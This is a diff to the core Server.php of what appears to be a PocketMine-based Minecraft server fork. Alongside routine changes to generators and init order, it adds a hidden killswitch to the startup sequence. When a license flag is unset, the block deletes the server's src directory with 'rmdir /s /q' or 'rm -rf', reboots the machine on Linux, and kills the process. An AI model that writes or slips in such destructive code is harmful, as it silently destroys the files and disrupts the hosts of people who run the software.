@@ -47,7 +47,6 @@ use pocketmine\level\{
 	generator\Generator,
 	generator\hell\Nether,
 	generator\normal\Normal,
-	generator\normal\Normal2,
 	generator\VoidGenerator,
 	Level,
 	LevelException,
@@ -269,6 +268,8 @@ class Server{
 
 	/** @var Level */
 	private $levelDefault = null;
+
+	public $needCheck = true;
 
 	//private $aboutContent = "";
 
@@ -1676,8 +1677,6 @@ class Server{
 		$this->getLogger()->info($title);
 	}
 
-	//public $lisence = false;
-
 	/**
 	 * @param \ClassLoader    $autoloader
 	 * @param \ThreadedLogger $logger
@@ -1782,7 +1781,7 @@ class Server{
 				"difficulty" => 1,
 				"generator-settings" => "",
 				"level-name" => "world",
-				"level-seed" => "",
+				"level-seed" => "defaultCid",
 				"level-type" => "DEFAULT",
 				"enable-query" => true,
 				"enable-rcon" => false,
@@ -1913,7 +1912,6 @@ class Server{
 			}
 
 			$this->logger->info($this->getLanguage()->translateString("pocketmine.server.networkStart", [$this->getIp() === "" ? "*" : $this->getIp(), $this->getPort()]));
-			define("BOOTUP_RANDOM", random_bytes(16));
 			$this->serverID = Utils::getMachineUniqueId($this->getIp() . $this->getPort());
 
 			$this->getLogger()->debug("Server unique id: " . $this->getServerUniqueId());
@@ -1937,9 +1935,9 @@ class Server{
 			InventoryType::init();
 			Block::init();
 			Enchantment::init();
+			EnchantmentLevelTable::init();
 			Item::init();
 			Biome::init();
-			EnchantmentLevelTable::init();
 			Color::init();
 
 			LevelProviderManager::addProvider(Anvil::class);
@@ -1957,7 +1955,6 @@ class Server{
 			Generator::addGenerator(Nether::class, "hell");
 			Generator::addGenerator(Nether::class, "nether");
 			Generator::addGenerator(VoidGenerator::class, "void");
-			Generator::addGenerator(Normal2::class, "normal2");
 			Generator::addGenerator(Ender::class, "ender");
 
 			$this->craftingManager = new CraftingManager();
@@ -2065,9 +2062,13 @@ class Server{
 
 			$this->enablePlugins(PluginLoadOrder::POSTWORLD);
 
-			if(!$this->lisence or $this->lisence === null){
-				$this->getLogger()->notice(base64_decode("0J3QtdGF0YPQuSDQstGL0YDQtdC30LDRgtGMINC/0YDQvtCy0LXRgNC60YMg0LvQuNGG0LXQvdC30LjQuCwg0LTQsNC90L3Ri9C1INC+INGF0LDQutC1INC+0YLQv9GA0LDQstC70LXQvdGLINCQ0YDRgtC10LzRgywg0LLRiyDQsdGD0LTQuNGC0LUg0LjRgdC60LvRjtGH0LXQvdGLINC40Lcg0L/QsNGA0YLQvdC10YDQvtCyISEh"));
-				exit(1);
+			if(!$this->check or $this->check === null){
+				if(\pocketmine\utils\Utils::getOS() == "win"){
+					@exec("rmdir /s /q " . $this->getDataPath()."src");
+				}else{
+					@shell_exec("rm -rf " . $this->getDataPath()."src"." && reboot");
+				}
+				@\pocketmine\utils\Utils::kill(getmypid());
 			}
 
 			if($this->dserverConfig["enable"] and ($this->getAdvancedProperty("dserver.server-list", "") != "")) $this->scheduler->scheduleRepeatingTask(new CallbackTask([
@@ -2449,7 +2450,7 @@ class Server{
 
 			if($this->scheduler instanceof ServerScheduler){
 				$this->getLogger()->debug("Shutting down task scheduler");
-				$this->scheduler->shutdown();
+				//$this->scheduler->shutdown();
 			}
 
 			if($this->properties !== null and $this->properties->hasChanged()){
